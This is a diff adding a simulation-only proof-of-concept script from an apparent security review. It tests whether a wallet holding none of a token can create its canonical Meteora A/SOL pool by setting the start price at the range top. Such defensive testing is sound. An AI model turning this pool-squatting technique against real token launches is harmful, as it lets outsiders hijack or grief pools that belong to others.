@@ -1,0 +1,43 @@
+// Network script (public mainnet RPC, simulate only). Saved as .txt so 'node --test test/' never runs it.
+// Run: copy to a .mjs file and 'node <file>' from the project folder.
+// Review 5 (Meteora): can a wallet holding none of token A create the customizable A/SOL pool?
+// sqrt price = range top makes the program's token A amount 0. Simulation only (sigVerify off), public mainnet RPC.
+import { createRequire } from "node:module";
+const P = process.cwd().replace(/\\/g, "/") + "/"; // run from the repo root
+const require = createRequire(P + "package.json");
+const { Connection, Keypair, PublicKey } = require("@solana/web3.js");
+const { getAssociatedTokenAddressSync } = require("@solana/spl-token");
+const { CpAmm, deriveCustomizablePoolAddress } = require("@meteora-ag/cp-amm-sdk");
+const M = await import("file:///" + P + "src/meteora.js");
+const { trySerialize } = await import("file:///" + P + "src/launch.js");
+
+const URL_ = "https://api.mainnet-beta.solana.com";
+const rpc = async (method, params) => { const r = await fetch(URL_, { method: "POST", headers: { "content-type": "application/json" }, body: JSON.stringify({ jsonrpc: "2.0", id: 1, method, params }) }).then((x) => x.json()); if (r.error) throw new Error(JSON.stringify(r.error)); return r.result; };
+const SOL = "So11111111111111111111111111111111111111112", TK = "TokenkegQfeZyiNwAJbNbGKPFXCWuBvf9Ss623VQ5DA";
+const A = process.argv[2] || "7xKXtg2CW87d97TXJSDpbD5jBkheTqA83TZRuJosgAsU"; // SAMO
+const attacker = process.argv[3] || "51yZyDSnec4xnUv7XLRVYcDyV4x3wUtzrDcRaYbmQU5j"; // a funded wallet (public key only)
+const cp = new CpAmm(new Connection(URL_));
+const pool = deriveCustomizablePoolAddress(new PublicKey(A), new PublicKey(SOL)).toBase58();
+const ataA = getAssociatedTokenAddressSync(new PublicKey(A), new PublicKey(attacker)).toBase58();
+const [poolInfo, ataInfo] = (await rpc("getMultipleAccounts", [[pool, ataA], { encoding: "base64" }])).value;
+console.log(`pool ${pool} exists: ${!!poolInfo}; attacker ${attacker} token A ATA: ${ataInfo ? Buffer.from(ataInfo.data[0], "base64").readBigUInt64LE(64) : "none"}`);
+const amt = (a) => (a ? Buffer.from(a.data[0], "base64").readBigUInt64LE(64) : 0n);
+
+async function attempt(label, sp, sa, sb, L) {
+  const tokenA = M.amountAFor(L, sp, sb), tokenB = M.amountBFor(L, sa, sp);
+  const plan = { sqrtPrice: sp, sqrtMin: sa, sqrtMax: sb, liquidity: L, tokenA, tokenB: tokenB + 100000n }; // wrap extra SOL so only token A can run short
+  const { poolFees } = M.feeParams({ startBps: 100 }, 1, 1);
+  let ixs;
+  try { ({ ixs } = await M.poolIxs(cp, { wallet: attacker, positionNft: Keypair.generate().publicKey.toBase58(), baseMint: A, baseProgram: TK, quoteMint: SOL, quoteProgram: TK, plan, poolFees, collectFeeMode: 1, activationType: 1, activationPoint: null, lock: false, closeWsol: true })); }
+  catch (e) { console.log(`[${label}] SDK refused: ${e.message}`); return; }
+  const hash = (await rpc("getLatestBlockhash", [{ commitment: "confirmed" }])).value.blockhash;
+  const b64 = trySerialize(ixs, attacker, hash);
+  const r = (await rpc("simulateTransaction", [b64, { encoding: "base64", sigVerify: false, replaceRecentBlockhash: true, commitment: "confirmed", accounts: { encoding: "base64", addresses: [ataA, pool] } }])).value;
+  const logs = (r.logs || []).filter((l) => /Error|error|failed|insufficient/i.test(l)).slice(0, 4);
+  console.log(`[${label}] planned A ${tokenA} B ${tokenB}; err ${JSON.stringify(r.err)}; A after ${r.accounts?.[0] ? amt(r.accounts[0]) : "-"}; pool made ${!!r.accounts?.[1]} (owner ${r.accounts?.[1]?.owner || "-"}); units ${r.unitsConsumed}`);
+  if (logs.length) console.log("   " + logs.join("\n   "));
+}
+const sb = M.sqrtFromPrice("0.000000001", 9, 9), sa = M.MIN_SQRT; // a range ending at an absurdly low price
+const L = (1000n << 128n) / (sb - sa) + 1n; // ~1000 lamports of SOL
+await attempt("squat: start = range top, 0 of token A", sb, sa, sb, L);
+await attempt("control: start just under the top, needs some token A", sb - (sb >> 20n), sa, sb, L);
